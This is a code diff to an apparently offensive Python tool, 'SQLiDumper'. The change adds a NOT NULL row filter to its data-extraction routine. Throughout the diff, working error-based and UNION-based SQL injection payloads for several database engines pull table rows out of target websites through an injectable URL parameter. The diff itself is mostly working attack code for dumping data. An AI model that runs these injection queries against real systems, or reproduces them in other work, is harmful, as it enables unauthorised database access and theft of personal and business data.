@@ -961,6 +961,18 @@ class SQLiDumper:
         logger.info(f"Enumerated {len(columns)} columns from table '{table}'")
         return columns
 
+    @staticmethod
+    def _build_not_null_where(columns: List[str], max_cols: int = 5) -> str:
+        """v7.0 Step 8: Build WHERE clause filtering all-NULL rows.
+
+        Returns e.g. 'col1 IS NOT NULL OR col2 IS NOT NULL'.
+        Empty string if no usable columns.
+        """
+        check_cols = columns[:max_cols]
+        if not check_cols:
+            return ""
+        return " OR ".join(f"{c} IS NOT NULL" for c in check_cols)
+
     async def extract_data(self, sqli: SQLiResult, table: str, columns: List[str],
                            session: aiohttp.ClientSession, limit: int = None) -> List[Dict]:
         """Extract actual data from a table using union or error-based injection.
@@ -983,6 +995,11 @@ class SQLiDumper:
         base, params = scanner._parse_url(sqli.url)
         original = params[sqli.parameter][0] if isinstance(params[sqli.parameter], list) else params[sqli.parameter]
         
+        # v7.0 Step 8: Build NOT NULL filter to skip all-NULL rows
+        _nn_where = self._build_not_null_where(columns)
+        _nn_sql = f" WHERE ({_nn_where})" if _nn_where else ""
+        _nn_and = f" AND ({_nn_where})" if _nn_where else ""
+        
         # ── Error-based extraction ──
         if sqli.injection_type == "error":
             logger.info(f"Error-based data extraction from {table} ({len(columns)} cols, limit={limit})")
@@ -995,7 +1012,7 @@ class SQLiDumper:
                     concat_parts = ",".join([f"IFNULL({c},'NULL')" for c in columns])
                     val = await self._error_extract(
                         sqli, session,
-                        f"SELECT CONCAT_WS(0x7c7c,{concat_parts}) FROM {table} LIMIT {row_idx},1"
+                        f"SELECT CONCAT_WS(0x7c7c,{concat_parts}) FROM {table}{_nn_sql} LIMIT {row_idx},1"
                     )
                     if not val:
                         # CONCAT may be too long for error (~32 char limit), try column-by-column
@@ -1004,7 +1021,7 @@ class SQLiDumper:
                             for col in columns:
                                 cval = await self._error_extract(
                                     sqli, session,
-                                    f"SELECT IFNULL({col},'NULL') FROM {table} LIMIT {row_idx},1"
+                                    f"SELECT IFNULL({col},'NULL') FROM {table}{_nn_sql} LIMIT {row_idx},1"
                                 )
                                 if cval is not None:
                                     row[col] = cval
@@ -1017,7 +1034,7 @@ class SQLiDumper:
                                     for col in columns:
                                         cv = await self._error_extract(
                                             sqli, session,
-                                            f"SELECT IFNULL({col},'NULL') FROM {table} LIMIT {ri},1"
+                                            f"SELECT IFNULL({col},'NULL') FROM {table}{_nn_sql} LIMIT {ri},1"
                                         )
                                         if cv is not None:
                                             rw[col] = cv
@@ -1056,7 +1073,7 @@ class SQLiDumper:
                         not_in = f" AND {columns[0]} NOT IN ({','.join(repr(s) for s in seen)})"
                     val = await self._error_extract(
                         sqli, session,
-                        f"SELECT TOP 1 {concat_parts} FROM {table} WHERE 1=1{not_in}"
+                        f"SELECT TOP 1 {concat_parts} FROM {table} WHERE 1=1{_nn_and}{not_in}"
                     )
                     if not val:
                         break
@@ -1073,7 +1090,7 @@ class SQLiDumper:
                     )
                     val = await self._error_extract(
                         sqli, session,
-                        f"SELECT {concat_parts} FROM {table} LIMIT 1 OFFSET {row_idx}"
+                        f"SELECT {concat_parts} FROM {table}{_nn_sql} LIMIT 1 OFFSET {row_idx}"
                     )
                     if not val:
                         break
@@ -1120,7 +1137,7 @@ class SQLiDumper:
                 
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM {table} LIMIT {row_idx},1{suffix}"
+                        f"FROM {table}{_nn_sql} LIMIT {row_idx},1{suffix}"
                     )
                     
                     test_params = params.copy()
@@ -1162,7 +1179,7 @@ class SQLiDumper:
                 null_list_copy = null_list.copy()
                 null_list_copy[col_idx] = (
                     f"STUFF((SELECT TOP {limit} CHAR(60)+CHAR(98)+CHAR(114)+CHAR(62)+"
-                    f"{concat_cols} FROM {table} FOR XML PATH('')),1,0,'')"
+                    f"{concat_cols} FROM {table}{_nn_sql} FOR XML PATH('')),1,0,'')"
                 )
                 
                 query = f"{prefix}UNION ALL SELECT {','.join(null_list_copy)}{suffix}"
@@ -1199,7 +1216,7 @@ class SQLiDumper:
                     )
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM {table} LIMIT 1 OFFSET {row_idx}{suffix}"
+                        f"FROM {table}{_nn_sql} LIMIT 1 OFFSET {row_idx}{suffix}"
                     )
                     test_params = params.copy()
                     test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
@@ -1240,7 +1257,7 @@ class SQLiDumper:
                     null_list_copy[col_idx] = f"{marker_s_chr}||{concat_cols}||{marker_e_chr}"
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM (SELECT {','.join(columns)}, ROWNUM rn FROM {table}) "
+                        f"FROM (SELECT {','.join(columns)}, ROWNUM rn FROM {table}{_nn_sql}) "
                         f"WHERE rn={row_idx + 1}{suffix}"
                     )
                     test_params = params.copy()
@@ -1280,7 +1297,7 @@ class SQLiDumper:
                     )
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM {table} LIMIT 1 OFFSET {row_idx}{suffix}"
+                        f"FROM {table}{_nn_sql} LIMIT 1 OFFSET {row_idx}{suffix}"
                     )
                     test_params = params.copy()
                     test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
